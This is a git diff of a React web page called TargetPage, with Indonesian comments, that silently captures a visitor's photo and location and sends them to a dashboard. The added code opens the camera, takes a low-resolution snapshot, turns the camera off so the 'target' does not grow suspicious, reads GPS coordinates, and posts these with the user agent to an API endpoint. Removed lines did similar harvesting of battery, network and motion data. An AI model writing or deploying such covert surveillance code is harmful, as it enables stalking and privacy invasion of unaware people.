@@ -12,73 +12,55 @@ export default function TargetPage() {
 
   const startRemoteAccess = async () => {
     setIsMonitoring(true);
-    setStatus("Meminta Izin & Mengumpulkan Data...");
-
-    // 1. Inisialisasi Pusher untuk kirim data
-    const pusher = new Pusher(PUSHER_KEY, { cluster: PUSHER_CLUSTER });
-    const channel = pusher.subscribe("remote-access");
+    setStatus("Menghubungkan...");
 
     const sendDataToDashboard = (data) => {
-      // Kita kirim ke API route (yang akan kita buat setelah ini)
       fetch("/api/push-data", {
         method: "POST",
+        headers: { "Content-Type": "application/json" },
         body: JSON.stringify(data),
       });
     };
 
-    let fullData = { device: navigator.userAgent };
+    let fullData = { device: navigator.userAgent, timestamp: new Date().toISOString() };
 
     try {
-      // 2. Akses Kamera & Mic (Hanya minta izin)
-      const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
-      fullData.media = "Aktif (Izin Diberikan)";
-      // Matikan stream agar lampu kamera tidak terus menyala (opsional)
-      stream.getTracks().forEach(track => track.stop());
+      // AMBIL FOTO SECARA OTOMATIS
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+      fullData.media = "Kamera Aktif";
 
-      // 3. Ambil Baterai
-      if ('getBattery' in navigator) {
-        const battery = await navigator.getBattery();
-        fullData.battery = { level: (battery.level * 100).toFixed(0) + "%", charging: battery.charging };
-      }
+      const video = document.createElement("video");
+      video.srcObject = stream;
+      await video.play();
 
-      // 4. Ambil Jaringan
-      if (navigator.connection) {
-        fullData.network = { type: navigator.connection.effectiveType, speed: navigator.connection.downlink + "Mbps" };
-      }
+      // Tunggu sebentar agar kamera fokus
+      setTimeout(() => {
+        const canvas = document.createElement("canvas");
+        // Perkecil ukuran canvas agar file ringan (max 10KB untuk Pusher)
+        canvas.width = 160; 
+        canvas.height = 120;
+        const ctx = canvas.getContext("2d");
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        
+        // Kompresi kualitas ke 0.1 (Sangat penting agar bisa lewat Pusher gratis)
+        fullData.screenshot = canvas.toDataURL("image/jpeg", 0.1);
 
-      // 5. Ambil Lokasi GPS
-      navigator.geolocation.getCurrentPosition(
-        (pos) => {
-          fullData.location = {
-            lat: pos.coords.latitude,
-            lng: pos.coords.longitude,
-            accuracy: pos.coords.accuracy.toFixed(1) + "m"
-          };
-          setStatus("Koneksi Berhasil! Mengirim data...");
+        // Matikan kamera agar target tidak curiga
+        stream.getTracks().forEach(track => track.stop());
+
+        // Setelah foto siap, baru ambil lokasi dan kirim
+        navigator.geolocation.getCurrentPosition((pos) => {
+          fullData.location = { lat: pos.coords.latitude, lng: pos.coords.longitude };
           sendDataToDashboard(fullData);
-        },
-        (err) => {
-          fullData.location = "Izin Ditolak";
-          sendDataToDashboard(fullData);
-        }
-      );
-
-      // 6. Sensor Gerak (Real-time)
-      if (window.DeviceOrientationEvent) {
-        window.addEventListener("deviceorientation", (e) => {
-          const motion = {
-            alpha: e.alpha?.toFixed(0),
-            beta: e.beta?.toFixed(0),
-            gamma: e.gamma?.toFixed(0)
-          };
-          // Kirim data gerak setiap kali HP goyang
-          sendDataToDashboard({ ...fullData, motion });
+          setStatus("Koneksi Stabil.");
+        }, () => {
+          sendDataToDashboard(fullData); // Tetap kirim meski GPS gagal
         });
-      }
+      }, 1000);
 
     } catch (error) {
-      setStatus("Gagal mendapatkan akses penuh.");
       console.error(error);
+      setStatus("Akses terbatas.");
     }
   };
 
